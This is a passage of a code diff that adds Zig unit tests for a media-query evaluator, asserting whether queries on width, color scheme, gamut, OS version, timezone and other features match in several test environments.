+        .{ .query = "(prefers-contrast: increased)", .matches = false },
+        .{ .query = "(color-scheme: dark) and (prefers-color-scheme: dark)", .matches = true },
+        .{ .query = "(gamut: p3) and (color-gamut: srgb) and (color-gamut: p3)", .matches = true },
+        .{ .query = "(gamut: srgb)", .matches = false },
+        .{ .query = "(dynamic-type: accessibility3) and (locale: ar-SA)", .matches = true },
+        .{ .query = "(bold-text: false) and (min-rows: 30)", .matches = true },
+        .{ .query = "(bold-text)", .matches = false },
+        .{ .query = "(max-rows: 29)", .matches = false },
+        .{ .query = "(hover: none) and (pointer: none)", .matches = true },
+        .{ .query = "(tz: \"America/New_York\")", .matches = true },
+        .{ .query = "(tz: 'Europe/Berlin')", .matches = false },
+        .{ .query = "(spatial: none)", .matches = true },
+        .{ .query = "(spatial)", .matches = false },
+        .{ .query = "not (spatial: none)", .matches = false },
+    });
+
+    const window = MediaEnvironment{ .viewport_width = 700, .viewport_height = 500, .profile = .{ .params = @constCast(&[_]types.KeyValue{
+        .{ .key = "os", .value = "26.1.2" },
+    }) } };
+    try expectCases(aa, &window, &.{
+        .{ .query = "all", .matches = true },
+        .{ .query = "only all", .matches = true },
+        .{ .query = "not all", .matches = false },
+        .{ .query = "screen", .matches = true },
+        .{ .query = "only screen and (600px <= width)", .matches = true },
+        .{ .query = "print", .matches = false },
+        .{ .query = "only print", .matches = false },
+        .{ .query = "print and (width >= 600px)", .matches = false },
+        .{ .query = "not print", .matches = true },
+        .{ .query = "not screen and (width >= 800px)", .matches = true },
+        .{ .query = "not screen and (width >= 600px)", .matches = false },
+        .{ .query = "(600px <= width)", .matches = true },
+        .{ .query = "(800px <= width)", .matches = false },
+        .{ .query = "(700px > width)", .matches = false },
+        .{ .query = "(os >= 26.1.2)", .matches = true },
+        .{ .query = "(os >= 26.1.3)", .matches = false },
+        .{ .query = "(26.1.1 < os)", .matches = true },
+        .{ .query = "(os: 26.1.2)", .matches = true },
+    });
+
+    // Nothing is known here, so every feature is false.
+    const silent = MediaEnvironment{ .color_scheme = .system, .profile = .{} };
+    try expectCases(aa, &silent, &.{
+        .{ .query = "(target)", .matches = false },
+        .{ .query = "(os)", .matches = false },
+        .{ .query = "(os >= 1.0)", .matches = false },
+        .{ .query = "(cols >= 1)", .matches = false },
+        .{ .query = "not (cols >= 90)", .matches = true },
+        .{ .query = "not (min-cols: 90)", .matches = true },
+        .{ .query = "not (dynamic-type: large)", .matches = true },
+        .{ .query = "(prefers-color-scheme: light)", .matches = false },
+        .{ .query = "(prefers-color-scheme)", .matches = false },
+        .{ .query = "(color-gamut: srgb)", .matches = false },
+        .{ .query = "(color-gamut)", .matches = false },
+        .{ .query = "(orientation: portrait)", .matches = false },
+        .{ .query = "(orientation)", .matches = false },
+        .{ .query = "(hover: none)", .matches = false },
+        .{ .query = "(pointer: coarse)", .matches = false },
+        .{ .query = "(spatial: none)", .matches = true },
+        .{ .query = "not (nonsense: 1)", .matches = false },
+    });
 }
